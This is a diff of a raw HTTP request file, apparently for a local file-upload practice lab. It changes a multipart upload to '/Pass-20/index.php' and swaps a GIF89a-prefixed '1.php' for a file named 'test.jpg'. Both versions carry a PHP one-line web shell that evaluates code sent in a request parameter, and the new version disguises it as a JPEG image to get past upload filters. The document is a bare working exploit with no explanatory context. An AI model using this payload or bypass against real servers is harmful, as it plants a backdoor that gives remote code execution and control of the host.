@@ -1,31 +1,17 @@
-POST /Pass-18/index.php HTTP/1.1
-Host: 127.0.0.1
-Cache-Control: max-age=0
-Upgrade-Insecure-Requests: 1
-Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryaG2MuLTAP5U9rPKF
-Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
-sec-ch-ua-platform: "macOS"
-Origin: http://127.0.0.1
-Referer: http://127.0.0.1/Pass-18/index.php
-sec-ch-ua-mobile: ?0
-Sec-Fetch-Mode: navigate
-User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/149.0.0.0 Safari/537.36
-Sec-Fetch-Site: same-origin
-Accept-Encoding: gzip, deflate, br, zstd
-Accept-Language: zh-CN,zh;q=0.9
-sec-ch-ua: "Google Chrome";v="149", "Chromium";v="149", "Not)A;Brand";v="24"
-Sec-Fetch-User: ?1
-Sec-Fetch-Dest: document
-Content-Length: 321
+POST /Pass-20/index.php HTTP/1.1
+Host: 127.0.0.1:4567
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW
+Content-Length: 312
+User-Agent: Mozilla/5.0
+Connection: close
 
-------WebKitFormBoundaryaG2MuLTAP5U9rPKF
-Content-Disposition: form-data; name="upload_file"; filename="1.php"
-Content-Type: text/php
+------WebKitFormBoundary7MA4YWxkTrZu0gW
+Content-Disposition: form-data; name="upload_file"; filename="test.jpg"
+Content-Type: image/jpeg
 
-GIF89a
-<?php @eval($_REQUEST['a']);?>
-------WebKitFormBoundaryaG2MuLTAP5U9rPKF
+<?php @eval($_POST["a"]);?>
+------WebKitFormBoundary7MA4YWxkTrZu0gW
 Content-Disposition: form-data; name="submit"
 
-上传
-------WebKitFormBoundaryaG2MuLTAP5U9rPKF--
+upload
+------WebKitFormBoundary7MA4YWxkTrZu0gW--
